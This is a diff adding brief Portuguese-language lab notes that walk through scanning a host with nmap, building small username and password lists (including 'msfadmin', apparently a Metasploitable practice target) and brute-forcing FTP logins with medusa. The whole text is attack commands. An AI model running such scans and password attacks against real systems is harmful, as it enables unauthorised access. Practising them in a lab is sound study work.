@@ -1,0 +1,10 @@
+- Alcançando serviço ftp
+ping -c 3 (digite o ip )
+nmap -sV -p 21,22,80,445,139 (digite o ip)
+ftp (digite o ip)
+
+( Criação de arquivos de usuarios e senhas comuns)
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt 
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+( comando para buscar )
+medusa -h (digite o ip) -U users.txt -P pass.txt -M ftp -t 6 
